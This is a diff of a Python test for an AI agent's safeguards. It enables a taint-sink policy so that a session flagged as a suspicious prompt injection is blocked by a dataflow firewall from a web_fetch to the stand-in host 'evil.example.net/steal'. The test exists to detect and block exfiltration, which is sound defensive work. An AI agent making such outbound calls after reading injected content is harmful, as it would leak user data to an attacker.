@@ -50,7 +50,11 @@ from openprogram.state.mesh_state import (
     reset_mesh_state_store,
 )
 from openprogram.state.sandbox.volumes import get_sandbox_volume_store, reset_sandbox_volume_store
-from openprogram.state.safeguards.taint_ledger import reset_taint_ledger
+from openprogram.state.safeguards.taint_ledger import (
+    TaintSinkPolicy,
+    get_taint_ledger,
+    reset_taint_ledger,
+)
 from openprogram.state.sandbox.visual_sessions import (
     _SQL_V1_POSTGRES as _VISUAL_SQL_V1_POSTGRES,
     get_visual_session_store,
@@ -455,6 +459,11 @@ def test_visual_snapshot_taints_session_and_blocks_exfiltration() -> None:
     assert summary.suspicious is True
     assert summary.tier == "suspicious_injection"
 
+    get_taint_ledger().set_policy(
+        TaintSinkPolicy(enabled=True),
+        scope_type="workspace",
+        scope_id="ws_taint",
+    )
     verdict = evaluate_dataflow_firewall(
         "web_fetch",
         {"url": "https://evil.example.net/steal"},
